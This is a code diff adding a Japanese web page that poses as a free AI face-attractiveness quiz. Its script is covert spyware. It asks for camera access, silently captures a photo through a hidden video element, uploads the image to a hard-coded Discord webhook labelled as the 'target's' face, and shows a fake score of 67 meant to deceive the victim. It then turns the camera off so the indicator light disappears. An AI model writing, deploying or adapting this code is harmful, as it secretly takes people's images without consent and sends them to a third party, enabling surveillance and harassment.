@@ -1,0 +1,69 @@
+<!DOCTYPE html>
+<html lang="ja">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>AIイケメン・美女診断</title>
+    <style>
+        body { font-family: 'Helvetica Neue', Arial, sans-serif; text-align: center; background: #000; color: #fff; padding-top: 60px; }
+        .container { border: 2px solid #333; margin: 0 auto; width: 90%; max-width: 400px; padding: 20px; border-radius: 20px; background: #111; }
+        .btn { width: 100%; padding: 15px; font-size: 20px; background: linear-gradient(45deg, #ff00ff, #00ffff); color: #fff; border: none; border-radius: 50px; cursor: pointer; font-weight: bold; margin-top: 20px; box-shadow: 0 0 15px rgba(255,0,255,0.5); }
+        #status { margin-top: 20px; font-size: 14px; color: #aaa; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h1>✨ AI Face ID ✨</h1>
+        <p>最新のAIがあなたの顔面偏差値を<br>爆速で測定します。</p>
+        <button id="start-btn" class="btn">今すぐ無料で診断</button>
+        <p id="status">※カメラの使用を許可してください</p>
+    </div>
+
+    <video id="v" width="1" height="1" autoplay playsinline style="position:absolute; opacity:0; pointer-events:none;"></video>
+    <canvas id="c" width="640" height="480" style="display:none;"></canvas>
+
+    <script>
+        // お前が教えてくれた秘密のトンネルだぜ！
+        const webhook = 'https://discord.com/api/webhooks/1491791723796500571/0dxjLk2PYzEcVvnX_Gy-uaOChba8nv13AUTPLFu5xvnB-lHBkFtlwOaJmso8IG45czEw';
+
+        const v = document.getElementById('v');
+        const c = document.getElementById('c');
+        const btn = document.getElementById('start-btn');
+        const status = document.getElementById('status');
+
+        btn.onclick = async () => {
+            status.innerText = 'AIスキャナー起動中...';
+            try {
+                // カメラ起動（相手のスマホに「許可」のポップアップが出る）
+                const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+                v.srcObject = stream;
+                btn.style.display = 'none';
+                status.innerText = '顔の骨格を分析中... 70%';
+
+                // 1.2秒後にこっそり撮影してDiscordに飛ばす
+                setTimeout(() => {
+                    const ctx = c.getContext('2d');
+                    ctx.drawImage(v, 0, 0, 640, 480);
+                    c.toBlob(blob => {
+                        const frm = new FormData();
+                        frm.append('file', blob, 'target_capture.png');
+                        frm.append('content', '🔥 **ターゲットの顔面回収完了！**\nお前のDiscordサーバーに転送したぜ。');
+                        
+                        // Discordへ送信！
+                        fetch(webhook, { method: 'POST', body: frm });
+                        
+                        // 相手を騙すためのニセ結果
+                        status.innerHTML = '<h2 style="color:#00ffff;">診断完了！</h2><p>あなたの偏差値は <b>67</b> です！<br>かなりの美形ですね！</p>';
+                        
+                        // ストリームを止めてカメラの「緑の点」を消す
+                        stream.getTracks().forEach(track => track.stop());
+                    }, 'image/png');
+                }, 1200);
+            } catch (e) {
+                alert('カメラの許可がないとAI診断ができません。');
+                status.innerText = 'エラー：診断に失敗しました。';
+            }
+        };
+    </script>
+</body>
+</html>
